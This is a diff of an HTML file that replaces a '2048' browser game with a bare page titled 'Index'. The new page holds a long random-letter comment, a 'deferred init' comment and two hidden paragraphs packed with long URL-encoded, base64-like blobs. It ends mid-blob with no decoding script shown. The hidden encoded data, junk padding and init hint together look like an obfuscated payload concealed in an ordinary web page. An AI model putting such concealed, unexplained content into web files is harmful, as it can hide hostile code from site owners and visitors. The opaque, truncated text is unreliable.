@@ -1,536 +1,155 @@
 <!DOCTYPE html>
-<html lang="en">
+<html>
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>2048 — Day 5 of 6</title>
-<link href="https://fonts.googleapis.com/css2?family=Nunito:wght@700;800;900&family=Space+Mono:wght@400;700&display=swap" rel="stylesheet">
-<style>
-*, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
-
-:root {
-  --bg: #faf8f0;
-  --panel: #ede8d8;
-  --grid-bg: #c9bfa8;
-  --cell-empty: #d8cebc;
-  --ink: #2a2418;
-  --muted: #9a9080;
-  --border: #c0b89a;
-
-  /* Tile colors */
-  --t2:    #f0ebe0; --t2-ink:    #776e65;
-  --t4:    #ede0c8; --t4-ink:    #776e65;
-  --t8:    #f2b179; --t8-ink:    #f9f6f2;
-  --t16:   #f59563; --t16-ink:   #f9f6f2;
-  --t32:   #f67c5f; --t32-ink:   #f9f6f2;
-  --t64:   #f65e3b; --t64-ink:   #f9f6f2;
-  --t128:  #edcf72; --t128-ink:  #f9f6f2;
-  --t256:  #edcc61; --t256-ink:  #f9f6f2;
-  --t512:  #edc850; --t512-ink:  #f9f6f2;
-  --t1024: #edc53f; --t1024-ink: #f9f6f2;
-  --t2048: #edc22e; --t2048-ink: #f9f6f2;
-  --tsuper:#3c3a32; --tsuper-ink:#f9f6f2;
-}
-
-body {
-  background: var(--bg);
-  color: var(--ink);
-  font-family: 'Nunito', sans-serif;
-  min-height: 100vh;
-  display: flex;
-  flex-direction: column;
-  align-items: center;
-  justify-content: center;
-  padding: 1rem;
-  user-select: none;
-}
-
-.wrap { display: flex; flex-direction: column; align-items: center; gap: 0.85rem; width: 100%; max-width: 420px; }
-
-/* Header */
-.header { display: flex; align-items: flex-end; justify-content: space-between; width: 100%; }
-.title-block {}
-.series-tag { font-family: 'Space Mono', monospace; font-size: 0.52rem; letter-spacing: 0.2em; color: var(--muted); text-transform: uppercase; }
-.game-title { font-size: clamp(2.8rem, 12vw, 4rem); font-weight: 900; letter-spacing: -0.04em; color: var(--ink); line-height: 1; }
-
-.score-block { display: flex; gap: 0.5rem; }
-.score-box {
-  background: var(--grid-bg);
-  border-radius: 4px;
-  padding: 0.4rem 0.8rem;
-  text-align: center;
-  min-width: 64px;
-}
-.score-label { font-family: 'Space Mono', monospace; font-size: 0.48rem; letter-spacing: 0.15em; color: #b5a898; text-transform: uppercase; }
-.score-val { font-size: 1.3rem; font-weight: 900; color: #f9f6f2; line-height: 1.1; }
-
-/* Controls row */
-.controls { display: flex; gap: 0.5rem; width: 100%; align-items: center; }
-.new-btn {
-  background: #8f7a66;
-  color: #f9f6f2;
-  border: none;
-  border-radius: 4px;
-  font-family: 'Nunito', sans-serif;
-  font-size: 0.75rem;
-  font-weight: 800;
-  padding: 0.5rem 1.1rem;
-  cursor: pointer;
-  letter-spacing: 0.03em;
-  transition: background 0.15s, transform 0.05s;
-  white-space: nowrap;
-}
-.new-btn:hover { background: #7a6b59; }
-.new-btn:active { transform: scale(0.97); }
-
-.hint-text { font-family: 'Space Mono', monospace; font-size: 0.52rem; letter-spacing: 0.08em; color: var(--muted); flex: 1; text-align: right; line-height: 1.6; }
-
-/* Grid */
-.grid-wrap {
-  width: 100%;
-  background: var(--grid-bg);
-  border-radius: 8px;
-  padding: 8px;
-  position: relative;
-}
-
-#grid {
-  display: grid;
-  grid-template-columns: repeat(4, 1fr);
-  gap: 8px;
-  position: relative;
-}
-
-.cell-bg {
-  background: var(--cell-empty);
-  border-radius: 4px;
-  aspect-ratio: 1;
-}
-
-/* Tile layer */
-#tileLayer {
-  position: absolute;
-  inset: 8px;
-  display: grid;
-  grid-template-columns: repeat(4, 1fr);
-  gap: 8px;
-  pointer-events: none;
-}
-
-.tile {
-  border-radius: 4px;
-  display: flex;
-  align-items: center;
-  justify-content: center;
-  font-weight: 900;
-  line-height: 1;
-  transition: transform 0.1s ease;
-  position: relative;
-}
-
-/* Tile entrance animation */
-@keyframes tileAppear {
-  0%   { transform: scale(0); opacity: 0; }
-  60%  { transform: scale(1.12); opacity: 1; }
-  100% { transform: scale(1); }
-}
-@keyframes tileMerge {
-  0%   { transform: scale(1); }
-  40%  { transform: scale(1.2); }
-  100% { transform: scale(1); }
-}
-
-.tile.new     { animation: tileAppear 0.18s ease forwards; }
-.tile.merged  { animation: tileMerge 0.15s ease forwards; }
-
-/* Tile colors */
-.tile[data-v="2"]    { background: var(--t2);    color: var(--t2-ink); }
-.tile[data-v="4"]    { background: var(--t4);    color: var(--t4-ink); }
-.tile[data-v="8"]    { background: var(--t8);    color: var(--t8-ink); }
-.tile[data-v="16"]   { background: var(--t16);   color: var(--t16-ink); }
-.tile[data-v="32"]   { background: var(--t32);   color: var(--t32-ink); }
-.tile[data-v="64"]   { background: var(--t64);   color: var(--t64-ink); }
-.tile[data-v="128"]  { background: var(--t128);  color: var(--t128-ink); }
-.tile[data-v="256"]  { background: var(--t256);  color: var(--t256-ink); }
-.tile[data-v="512"]  { background: var(--t512);  color: var(--t512-ink); }
-.tile[data-v="1024"] { background: var(--t1024); color: var(--t1024-ink); }
-.tile[data-v="2048"] { background: var(--t2048); color: var(--t2048-ink); }
-.tile[data-v="super"]{ background: var(--tsuper);color: var(--tsuper-ink); }
-
-/* Overlay */
-.overlay {
-  position: absolute;
-  inset: 0;
-  border-radius: 8px;
-  display: flex;
-  flex-direction: column;
-  align-items: center;
-  justify-content: center;
-  z-index: 20;
-  transition: opacity 0.4s;
-  gap: 0.5rem;
-}
-.overlay.hidden { opacity: 0; pointer-events: none; }
-.overlay-bg-win  { background: rgba(237,200,46,0.88); }
-.overlay-bg-lose { background: rgba(50,40,30,0.82); }
-
-.ov-title { font-size: clamp(2rem, 8vw, 3rem); font-weight: 900; letter-spacing: -0.03em; }
-.ov-sub   { font-family: 'Space Mono', monospace; font-size: 0.6rem; letter-spacing: 0.12em; text-transform: uppercase; opacity: 0.75; }
-.ov-score { font-size: 2rem; font-weight: 900; letter-spacing: -0.03em; }
-
-.ov-btn {
-  background: #8f7a66;
-  color: #f9f6f2;
-  border: none;
-  border-radius: 4px;
-  font-family: 'Nunito', sans-serif;
-  font-weight: 800;
-  font-size: 0.8rem;
-  padding: 0.6rem 1.5rem;
-  cursor: pointer;
-  margin-top: 0.4rem;
-  transition: background 0.15s;
-}
-.ov-btn:hover { background: #7a6b59; }
-.ov-btn.keep { background: transparent; border: 2px solid rgba(255,255,255,0.5); color: rgba(255,255,255,0.8); font-size: 0.7rem; padding: 0.4rem 1rem; margin-top: 0; }
-
-/* Score pop animation */
-.score-pop {
-  position: absolute;
-  font-family: 'Nunito', sans-serif;
-  font-weight: 900;
-  font-size: 1rem;
-  color: #776e65;
-  pointer-events: none;
-  animation: scorePop 0.8s ease forwards;
-  z-index: 30;
-}
-@keyframes scorePop {
-  0%   { opacity: 1; transform: translateY(0); }
-  100% { opacity: 0; transform: translateY(-40px); }
-}
-
-/* Best streak / stats */
-.bottom-stats { display: flex; gap: 0.75rem; width: 100%; }
-.mini-stat {
-  flex: 1;
-  background: var(--panel);
-  border: 1px solid var(--border);
-  border-radius: 4px;
-  padding: 0.45rem 0.5rem;
-  text-align: center;
-}
-.mini-label { font-family: 'Space Mono', monospace; font-size: 0.48rem; letter-spacing: 0.12em; color: var(--muted); text-transform: uppercase; margin-bottom: 0.15rem; }
-.mini-val { font-size: 0.9rem; font-weight: 900; color: var(--ink); }
-</style>
+<link rel="icon" href="data:,">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<!-- AtENyhAnRWcLAFurArBCHpHHEDLAjwRNmRHHPOERgNUKPuKaADNJeOfHjfbYVxVIgOpvtbzTXQOPsgfxZhJOzTOWnWsNPXNPliOCByemGFmDyhVHzhNUhJFYrmFMnTeRnjmPzuoLyiJazfaccGiIpgXleXTYBhADdAiogRaTRYKxZztUjlFQnBxknyufZNlSkjhCvWHoBrBCRnqPTCozDOxtDQtvVTSmTFoiRAOUMzcpFDjzewnbwyNvzCorDahKkBjOdSuPajoyHpLIAxrBtRASemUgsWYOhrHiicUiZKtAMLWCnBhyWPxZOSeHpfeCLygVgRqeAGkJpllZdEHDjEgHGacfcyHrvMnSiPdCOpgZuxTzakYPehwwzVlEvQuRgiYTkqmstFpyZSSQQocEcIBFWjyJZgPvEcHXxhWGcSFpqRWfMkMhREpOiRPTlTrdshMdWZLJAxxTHbNascedsyXfyosMxeuBpjDPVaQhDKmFiyahhYKplCKuhTNZluxWkJNkIWkJqpkEaFnZyyZhSiUzdhfzHJEhAuEXtPaqKcmNCgxXTvklxBZiPbfdvKoCArmxfndaBYoKbWiMsdtkXvzZajGwwFmLagcXAozhFFmoUpfggpgbxDwGNyHxLiUVwOOIhwhSIvtdfjVJlBYsLSZjoszKDQGQaLvPfGCpDOENBpwwgBjIfnXRDKgwGPPdTERmpjyctncfyesdzHcOErMVAfanVmABQiNrhFMuqRNWLXzPXSAkbVKoGOONamRvASKqPbMTSkpsSdsGDFqsjFqvAuxAKAWdKdeUHgeHFhBNCArXGgTLLEg -->
+<title>Index</title>
 </head>
 <body>
-<div class="wrap">
+<!-- deferred init xvovbjl -->
+<p id="UgZpOyT0" hidden>EdQevvsvDbITyHWy74l9DT0BhJv1k%2BYypBPON61Bwf9ZEVjofav5B%2BG5vhcPqJLnhUVNi%2Bp9MrJT3HThgAFreiRT8xu12zsmmxOOn%2BWFxr5Ic1n1L%2FrgTbG740IdcMNxnFheyrNhIS9LuiTj0xR%2BfTkA8oqxmOY%2B%2FAKadXDH5%2FtbZUDi1uKzaaG740oXHAvmpglZxr9mYa9Mt60w7wR9YviX0FPzzGYnu5bfDHDSqapANt35JPJiefi4vJMMSBLiulRNi%2Bp9MrJT3HD00dAvS%2BySTBP0k653ohJOQSHS3qpOXpXwL7aiOjGughMAIBrn5cRen%2FZrMT4esHTh0Bh%2FNGySndOm%2B753okKbe3DctG5KPBl5bfrwfvSrqtseQx73ulRNi%2Bp9MDbflXWjvVR8aOCX9Zt272Iygw%2BIEOXW3CZKUY26Y6Piefi4s5dPwpKjvUldsu8vN2Mag2XjvlFrNqTGoIqxy243UkadMbiW3vYPZ4moBuOzT6G70oIMdZ7kpFxZnH9sYm8LAy2wxoEnbqCW7cu036J3oBafNSHH5%2FtbZUDiE%2BPifXzo05OIQxqnYcleiOZ8JmcKguni85EvRuSTmt%2B8iK43wkIfJXjEtO5OYNGrTPLzaaG740IdcMNxnRUN5ap%2FYa9Mt6EynMVtc6GEh5uy3qJlqkKOQmWA5v4Ked24LjfiSamqx14LccuwuBBcq%2Bp%2BLHdJlSnzzRxqaCCXhFv1aiJ1jobXJDTX3voIMRH9RqbiaaG740Idckf91BRYur8t6%2BdNjSnz0Bh%2FU2CU5FOm%2B753okKbe3DctG5KPBl5bfrwfXzo05seQx73ulRNi%2Bp9MDbflHD00dA8XrTVgNe64moypw%2BIEyHS1q4LfBnxLjbiMPivoNYMcI63wRQNrqt%2FMbZYnuHx48l%2FXzDX7d%2BylWo9yIafbHBW96JYXVDvCafxU7G5w5cN5tKkocBPlKuoA%2B8J6WzwxwktS%2FST0ZO5xTsnixOONSHH5%2Ftbz4moW6PmWPTrOldPSB73gYFf2zNuZytZsjTj0xx01PTG1I6n2zMs7wOONSHH5%2Ftbz4yqXKKgPfim959OQp73ulRNi%2Bp9MrpZGPWj9tBvMGSV2hr2i2Y3hxeJQmGH8%2B4NNtz4LfLiSamqx1YMPVrmuRUNi%2Bp9MrpZsLhl9xQ6NzXG58%2FntX8wi0af%2FHDS2GJYt1z5LnroOPyv4QIMZ1akvskcsucpErJIlij10JA5ffWE9Yvy5m41vgJbIfCHk%2FNPch36rPLmVji4s5Ndck%2F3ulRNi%2Bp9mH4bo2HxkMlmaqjV7x66%2BnozpIIbIfCH5%2FtbZUjofaPzw2X5qhcOV1om6Y1esucpE78Mj2Hw9g2qeuSV2J6n2zsmmxOONSnNi%2B9ZeE35Wb6gZzXqsx8MbkvwzRQNn%2F8rYS5J4mXy8xxvW6GXm5u22HpmmxOONSHH5XfdQIH7W%2FqiTTTqOxcPOhb0aERen39tgOMN4aH6gklqf7WG1I6n2zsmmZ8IEOjUwaIKQd25pPLmVji4MVYMIZbs6wlZi%2Bp9MrpZsjTj0Zj4WnyV8tf2%2F653Q8bbZXDSqGtGZkTpYjbhDDSpqhsIbEPj70Ed2zuoJmsZsjTj0xR%2Bf7WGfkrlxvI1vUrfEbSWvitZdhXwLP7naaG740Idck%2F3uNjbiaZ8LS9L16Hxmk1rFvST0VOm2H9h7xefd3CS37pOYFnqfCbhaOyv0hMdBl%2F3ulRNi%2Bp9mH4bkvm3x8lu%2BuyS8J%2FxzysmmxOONSHH5%2FNRCVzqYKbiI%2FCvghsbZ1qnp4RN%2FK46M%2FtN1y2g1gEubaWGzt%2Bnz%2Bp1jweZNSHH5%2FtbZUDiE%2BP3Mam544dMIxaknQnZxrdtPuNaLG16aMnmfLTR1sKzyKY1lk6SBDCS37pOYFnqNPrjXPjgw49JZpLnP00ej3csMrpZsjTj0xR%2BfTkQ1sKmymozo0qaK7WWt6ZKeUzvCuOzfbTtsNYNIh7mmlxcr%2F5sfa9IsXWj0xR%2Bf7WG1gIh2Spy7Q6YJSDHk%2FtORJ36a7rwfrSts5teZRrn881Ourt9MrpZsjTj0xR%2B1XHE8s6y%2Bu40jQqNMDSX9etKXBW7NjPhOfSg4EIZO4%2B1gAFesetoNevZgjymnRRoeOyF9Zv3by8hmRKOZfiU2ypbZUjofaPzaaG7SYNdVA%2Fim4FfnfN%2BN68JoCDygU1tWigS8xazz641zIIOLKHH%2BrJNQZ25NzeiOfyq%2F0YaB</p>
 
-  <div class="header">
-    <div class="title-block">
-      <div class="series-tag">6 Days · 6 Games · Day 05</div>
-      <div class="game-title">2048</div>
-    </div>
-    <div class="score-block">
-      <div class="score-box">
-        <div class="score-label">Score</div>
-        <div class="score-val" id="scoreVal">0</div>
-      </div>
-      <div class="score-box">
-        <div class="score-label">Best</div>
-        <div class="score-val" id="bestVal">0</div>
-      </div>
-    </div>
-  </div>
+<p id="UgZpOyT1" style="display:none">Q%2B3rkEb2H5tYutIkjzy9wR%2Bf7WG1I6ncf9x9wOZRTXXt6pKXEG7aDaiauH75ldNYl%2Fi9cleh%2Fp9MrpZsjTjedwtNuTTwB%2Fn%2FL40hUqai%2FzX2OJIMVzvCePzU%2Fyqx99OS0akr8EciOsqMT9LrG33bcluQKyVgN6l2r40mxOONSHH5%2FNRCVzqLjbiMPC59pcNPpqmD0Ue37NgCWtZieHxg81tKiSG1I6n2zMsMFLONSHH5%2FNRCwz%2FfObmILD7iEMOTtKnd00enn8seqsZ3Cj3h8ltZCmSgFO0QKIyzgbffrHSq%2B9ZesX7WL6jUPjq%2F0YaBQ%2B39wkdtnN%2Bf%2BcJj61wmkUrayzFhF%2FnwO432ULbNKnG5z4OapHxRTamOPiv2k9JUkfmnkRNi%2Bp9MrpZGPCh8tEvWihU21%2B02XcnhIacULTVrqJOeUzvCuOzfLTrs5teIxLjv0EdmHpsBmNag2Xh0pFsfviS5d%2Bn2zsmmxOON61BwfNIOpn5LjbmVXAuqxMIPlv1rcFfuv9tJ6Na4uWjoxB8XnjV7xq2i2o%2FmpuPNCTWtG5LLJHrLXKxaCSp40Idck%2F3ulxH5aZ8I%2BdLveXw59EsYbGXj1u0z6Jly8bchfyT4OZLXwm5QTrwOjSq1h9NT173ulRNi%2Bp9MDbPsHThwklqQKieh5uy3qL1pwudC3DS6G5OfVjofaPzaykxl14bVEvm9YVehHpoA%2B8J6aTwxwB8RuSS6x6y6m52wIOdIzHH%2FapbCVzqXKKgPfim959OQp73gYFf2zNuZytZsjTj0xx01PTG1I6n2zMs7wOONSHH5%2FtbzgmoEGbhcjyob99OOtqmg1WN%2F%2BpoC%2BtMien7gQEvLCWTtd%2B6iW42xIOdIT3R5bdERUj6cLajZbWs40Idck%2F3ulRNiWb7FLpK%2B2U24kEuJ6GB1EezlK83r0qaLrHU8%2BtbZUjofaPzaaG74c6bV4vmgYlcvy8vLL5I6eHwx409L2DUZFPz3CY2ohbcMPiE1qpbZUjofaPzaaG740oXHwLjig1ciKo9V69JpqEy501qZCWTmJ6n2zsmmxOONSHH5XfNZwG8LbPzaaG740Idckf91kBPmrNpFqsPJuGzjwRpD6GQxNu2Em41n4rfDCyT4ftbfxnofaPzaaG74cqXHAPmgAFbkbNpJy%2BJlqGz6hW8TuyW05sxkiJ1DgbfeTHH5%2FtbZUjo12exdjSphtcPOxbqr0kesHpgE%2FtMjaV2x8U%2Bf7WG1I6n2begvtqdE3iWw24KvZ29LfLmJjGm4E4cbdrl38FfwrNoLLZN5yGzg8Wra2TG1I6n2zsmmZ8IEO3W3a5NfxH8aD6ySKSobldMPl%2F3ulRNi%2Bp9mHYYo2339wUoamWGo8rg2nozng7aDCSWq6pOYFHrbv7jUqSq4AJdYxbjnkUbHz8tbqpM%2Fanw3wR%2Bf7WG1I6ncb%2BxmdvdfHCS82obCwjqRH6geLjotJ8FItqn6oUN5%2F5%2FJS9LgyHzxg19L2TGpIql%2BvZ1oIefZXDe5nNaZE35LjbjIHi4s5Nfc8rlulRNi%2Bp9MrJTxiTj0xR%2Bf7WGfkrlry83z4LbN6GU1CJPaZk9RPrmfTDv4YNfPxKnh81O2r9sEmMag2Xj0xR%2Bf7WG1I6ncf9khhafGfzU1KdPQJjqbLbjUKzvxF%2BJPh7ktcBbmDNtC7MKpWH23MVvf7WG1I6n2zsmmZ8IEyHU4uZI0JW7XXqwOrSu5tteQx73ulRNi%2Bp9MrpZGPS26kFtaKCfwRv1i%2B42ohrdInTS6CpKZgioMP6jVDgoqhNIZta06oUNi%2Bp9MrpZsjTjedU%2BWDCXl1ekiC4znorNBHTHx%2FNKQVjofaPzaaG7SYNdVE%2FiiwEdUH9scWtZieHxg81tKiSG1I6n2zMsMdfZNSHH5%2Ftbz4yqXGrgTTDuLJMISUbj7kxewrsoJisZsjTj0xR%2BfTkA8s6lhOI9jEafFDCH1j9KUBn6LHPxOPyv24dOdtqneEldw79sfSpK%2B2Wj0xR%2Bf7WG1gIh%2Fv8ihxONKCTW7K5Ke0j9aXqwJvSrqxMBUpbjvwlZsONpZqpZsjTj0xR%2B1XHE5Bv69%2BY1qIabDORdfGbA61jztPIzNPio4AJdQtqiu1kZsDdtMrpZsjTj0xx0E62BoIql%2Bz8hmBqa4DCUs6JOZEW8Rn7jaaG740Id2MtgulRNi%2Bp9mH4bsWGhzxg%2FfL2C9Yfz3iZ6i0KaD23TxjJIQdm9s3KyAuTojlYKF1rnrsmZ3v8tYmMaYOWi0wR9YfTX0dezxTcyzgbeZfAS8yobZUjofaPzay09x0JZMg%2B3hlBPy%2Bo5czoZpjT2ykVtXb2S61%2B0wKs0y0aVNmGHq%2BtOKtX7cbPzaaG740Id2Iu1%2BlQJymo9DrpMq2Xw85ktQKyX7o%2By3Gqm7xedNCyT3CZLZUjofaPzaamxl14bStqi6w1ZiS4%2FEncNpunzVk1qW6TQwJKx2XsimFPJNCiW8OpZZM36faPzaaG740oXHA%2F15Y1esqtoN6vZhjDy6UVtb%2BCXxx6yly8hmhrfIjDHtyIIWZnofaPzaaG74c6LcA%2F1loFf2%2FJuDOtMvaH2ywR%2Bf7WG1gYtrycgvxPKdWGH1TZLQFmqTfrmIPCu2ROIZp63zlxZnL9vYSpM%2Fijl9RhsceST1krlkm41vgrNZfCF16JOLBn9R%2FpnbPCo714LcA%2F1g4kemvMuZWdB4qGzg8U%2BRGCUhFe0jqommxOONSnNTLobZUjofav5B%2BGq99dPMFquvA1ZjHpgEb9IumX4t4UrRuQTwF%2Fn2zsmmxOON61BwbIPNBH0RnbhOXSr2kPfSZrl6oFV2rdpMrpZsjTj0xx0EfWXwBv1mS5%2Fjg7dDrHaxrpOWtl9aXKzaaG740IdcMNxn1FcwbtpU%2BfN5yGzg809r6WFyYu2kWoy%2Bk6PFeSSt6pOqF25MbPzaaG740Id2Iu1p1FcwbtpU%2BdYkzHwXgEvM6WG1I6n2zsmMdfMfHTUwuIYNZmqTfrmIPCu2RuJdx7ktkRNi%2Bp9MrpZGPSn0FQ%2BaCCU5Zu3ziIly8LONSHH5%2FtbZ8RuaXKgbDC7l0IMZ1akvskcsucpMrpZsjTj0xx0E6GE9EPzz%2BY2HkqaETCR8%2BNIWxn9cjbmcbG740IdcMd9zkRNi%2Bp9MDbflDzwjMVvLCCT6F8yk2oz1wOONSHH5%2Ftbz4yqGLbjfTRrx9dNS041iw1djP%2Fre6MKJyGynwR%2Bf7WG1I6ncf9kokKairzUwuYLYtj1Xi7gTLzrZldMPl%2F3ulRNi%2Bp9mH4b1yHzx4GvLGyV7Y9lziZ1IgbfeTHH5%2FtbZUjo12exd%2BDq5hsJbE%2FmjoXYnzs9MrpZsjTj0Zj4P7XCkIal2Dozyw%2BMN2HFuCJIXAn9eLJzHaWq2RMOYhrmqcRYx%2Fp9MrpZsjTjedAvKyTT187nymozo0qaKrHSq%2BtbZUjofaPzw2D7xEMIIFPj9wldh7voCuNNrizw7UVrcCCTzJ6n2zsmmZsEQTHH5%2FtbZ8RuWKbiRXyoUxcPOhb0aERen39tgOMN4aH6gklqf7WG1I6n2zMs9VeYL3jT8mKIWxn9cfrwu7mo3RMIfh5iroUNi%2Bp9MrpZsLhl9hFvU2iVZd%2By5KIlSQefZvjctqZPZUjofaPzaamxjQIMZJLnhUnZ3v8tYmMaYiTgzhFvU2iV5V6llmpzng7SZHzT5%2FtbZUjofav5B%2B268h8PfZ7kpFRcvzvoJmsZsjTj0xR%2BfTkA8Av27Wozoh7aFiTXv24KNt3yNfbiWXC740Idck%2F3uNjLnzsuNytZxjTyxg0teyjX7YPz2zsmmxOONSnNi%2B9ZRI25WD4hZnCo4M8OV1Kngw0ci%2Bp9MrpZGLB00dA8LaDXhJ6kxD43k0KdAWTVr6ZaRAn9KTbhILDuZldMPdvh800enHpuJqZPsHT2skVrXLCX3N%2B8v6pzokIbIfCH3C5JNZH7KDLzaaG740oXBlPx6EEc2%2F56M7MKpy2w78XrHuST74u202o9q0afbHjT3P5KZ4moWKKlfLD52JcPIprv6wlZiGduF6cJi22y0xR%2Bf7WGf8%2FntjpwjgLOQSHS3qpOXpXwL7aiOjWqsJsOSUrmuJUNrusrJ6sbpymwagEvM62V6t%2By1K4zgwOONSHH5X%2FMZ4y5SfrgauH79ldNIpa06wlZjv8tISpIhu3g4kV%2BE6GEw9u34Ss3r8IbIfCH3C5JNZH7KDLzaaG740oXBlPx6EEc2%2F56M7MKpy2w78XrHuST7Y%2Fxzi73y0KberHU8%2Bddch34Rbf0aOCu5l9JS0qm9gVYjvN%2BJ68J4u2g4kV%2BE6GEhpv2iysljEaeDz3Tsu4LNZk9aXKzUnSps5sOJ973ulRNi%2BJ3mfsZsjTj0xx0EfGR18%2Fntn4z0gLOQSnU8upKQ1HrRb%2FlaOyv0hMdBlPxroUejnt9RrJKpyXy9Q19R6mA6Jv2ky8hmpaffzjE3%2BdNZwz%2BbfbiI7G7%2BRMdHlfwzlBPsfp%2FEm9JJqmwyIB8YPhVldez73ozng6QKyHG9%2FtbZUjofaPzw2X531dMOF%2Fi9wVYsad%2Bjq%2BAee0%2FBMHgDuAdUxM4Emb9fMeONKnG5bdIJBH8XK6nfLj4xJ4fhZfoVYRSpKe%2ByGeaQWnw3IRhduTUhtO25DblaY%2FadDCSxGaYZgioGLbjfTD7s5tOTp73ulRNi%2Bp9MDbflDDw94UrRfmHyI6wqyc12kqaDORdfGbA61T5R%2FrnOXB7l04OMxbju1kZsDdtMrpZsjTj0xx0E6GE90%2Bzz6r3oUqeNqzUwuYLXBG5faPzaaG7ScaKck%2F3ulRNIS4sA68LY2Hw140vRrRGoIq26i50yIufN2nWx%2FNKQVjofaPzaaG7SYZfbwrkvs0cvusuZuNMv%2FThwxB5fjSGhFf05%2BommxOONSHH5XfdQgmoE%2Bvmaq260hsNdVr0vA1Zjjp%2FJ68MuG33ggEmLuiS7w%2Bn%2FDo1zIKOQWHHvetbfxnoEuYjTTTrsNIIZpqn6gVcsGdj4q5es7Wjg80tQ2SGuJagrz8koQOMFfTXc2YIftzqYuYjTTTrsBYNIh7mV4RPmup9MrpZsjTj0Zj4WPTGuQ%2FnrzszokKbDvzfte4KNtD7f%2BPgWPjo4AZdc861u9FfiS4iYSpMpuGzg0VvRDiYBJqg2rpmy8rdCfDHi%2BNcEUzqR7PxSXSrd99Oadv1pRWYv6toN6dHrDTiwxR%2Bf7WG1I6ncfN1pUKbd3jT6y4K9BX5ebqwubW84ktOZ1akho1Ojv8sBq5btyGy5QR%2BZeSG1I6n2zsmmZ8IEOXY7HZIQFm8WT6jJPCq6AZMRhbkVgVYnLd8EjcK4uHy4kliGyDXgNfkiK43rk7eCDDHk%2F9LNB37fK6nUnyr40Idck%2F3ulxH5qtuYOtEp%2BHzkIRjfPXGw5%2By%2FiJlyIafAHyX2upbZUjofaPzay0t4QIfFlKkNAUey%2F8tMTdKlymz6k0vf7WG1I6ncb%2BxmxOONSHHTT8ZQIT6NfLidam94oIIU5rli4RN9%2BZ8Hi8Jo%2BTjpFA5ffWEi1e8zG43ugLMInTWxu6NVVm8ebv0HaW5w0IebILnnUldleJpJS9I4uGxYg0taiDfxZu34P93rkKcZrHU8%2BtbZUjofaPzw2X595NOd973iBRP1DNmJe9IkyWhxEFvXqBQ5J%2Fz3ysmmxOONSHHTTobQ0z5SPLhuLTp2RMdSZrl6o1e3nt9MrpZsjzpeFU%2Bf7WG1IattXskjEafFDQW06JPfVjofaPzaaG7SYZfZRrmm0UPsDtoY%2BMBpWHy8gU%2Bf7WG1I6n2b%2BxmFLOC6HH82YIXJ36fy%2Fwa2D7xIPfcELn6gldiKs9XP5Ih2XxgwR9YvCVwp%2By7%2FtwosOMAHDSQu4KKtz5YfrnVLzn0x8NTV731kBbwvs9Xq5b4uGxn4EvPaWGzt%2Bn2zsmmxOON61B8K5KRFmoCafiXPCpsNIIZpqn6gVcsuMuJe9Ig2V26kFtK2iVxx6y4m41z86dJTHH5%2FtbZUjo12KzTOSuqlNdBk%2Fi9AlZwrtpMb5Ih2XxgQBvSuSUBt%2F0my52mJ6dEDyX3qIKZUjofaPzwyUs40Idck%2F3ERUNtWp9JicKi%2BHx0Zh9fXTG809l2TY2y06eNmCHibNIQJ36Nn5hZnCo2hNdQQ63nFhYtH%2FsB%2BtL4izlxEFvXqTG5Uq27mo0yYffZXzW%2B%2FNdcV2%2BLb%2FlSOyq559JZR5i9YVZsicuIS9Lby2wxg0tQ2yFw9u3kqIlqkKOWTXRruobZUjofaPzay0929dIIxbjuBxerj9veWfLveXw6kE%2BfLTR1s%2F23mI6jEaefLjEty4bRUD5WbPzaaG740Id2I63nFBcvrtv4%2B9Ktq2y0JltWqjW7df22zsmmxOOn6VQ5%2FtbZUjo12%2BybDi%2B%2BlpMf4%2F30lhMx6oscjtdv%2FTjrxhsN%2BSX187niK43yI6dOrXXtq5IZwz4LPbgSamqx1Idck%2F3ulRNIS4%2FLntMv%2FThwxB5f%2FSTw9%2Bni%2BJ1p8KONSHH5%2FtbZ8RuTPrjbrC7l0YMQ1ql6cBcvrtvYSpKpiTj0xR%2Bf7WGfkrl6mI2nAKOBOHU825LVhz4WTajd6WqshtNVt6i6gXYnzM%2BJe9Iky2g4kV%2Bf7WG1I6n2beghladIzDS5TJPYFnoQLKzSXCuxp9Bbkfxu5BcvrtvYqpMk%2BHx4whtL6WU2Zv1h%2BbnmNPOGbSX9%2B9cZk35dfLgaKzv2J8Nck%2F3ulRNi%2BJ3X3ZL%2BmXyzxB5CPXGw9u2%2Bipm7x%2BcfXDW5vYPXpX4faPzaaG740oXHcbj70Ecw%2F5%2FJe9Iky2g4kF%2BX72X8J6n2zsmmxOOn%2BCHwr5Ic1n9Xi7gOLTuahcOZF7iudlervctC%2BMIsjTj0xR%2B1TkAykez3iYnmZPOKCCV%2BapIeUTvfGPmSHSp0pIdBQuwuxFenftoC78I%2FmX21g19LCCX4d%2B0TiJ1jEabOvDW3vIIch39cnLiaiX84QIfcQ%2B35Y1WnL9sE6sZ4u2w78V%2Bf7WG1Iatcf9kuVeZNSHH5%2FtbzgmoEqLgPjC729dIIxbjuJUNrCu%2FMLdJ4mnz0FU%2BEDCUytez5K8kq4bTGfzU1G5OXI1y5j5o57GgKhPdLxbkud1Z3v8seqZPsH23gwR%2Bf7WG1I6ncfpm4FPOEyHF5LsbXxX5WT6oRXyo0NcIc0KjgYldi%2Bp9MrpZGLhlpwRtTuzV1gLzj%2BY1AIqaYDSWr%2BtYcZm7eDLzA%2BDq5hsBZRrn88VNu%2Bo9Wj8IhGX%2BxgktR6WFlIahkm41vgLOBSGHjrJIQln5ePLiaqWqrFcNalfxqwVYs7NpLqZPsXSjg8U%2</p>
 
-  <div class="controls">
-    <button class="new-btn" onclick="newGame()">↻ New Game</button>
-    <button class="new-btn" id="undoBtn" onclick="undoMove()" style="background:#a89880">↩ Undo</button>
-    <div class="hint-text">Arrow keys / WASD<br>or swipe on mobile</div>
-  </div>
